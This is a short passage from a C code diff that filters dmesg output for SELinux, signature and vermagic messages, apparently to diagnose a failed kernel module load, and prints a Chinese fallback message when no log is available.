++                    strstr(lb, "avc") || strstr(lb, "selinux") ||
++                    strstr(lb, "signature") || strstr(lb, "vermagic")) {
++                    printf("[dmesg] %s", lb);
++                    shown++;
++                }
++            }
++            pclose(pp);
++            if (!shown)
++                printf("[dmesg] 没有相关内核日志（可能被限制）\n");
++        }
++    }
+     return rc == 0 ? 0 : -(err ? err : EIO);
+ }
+ 
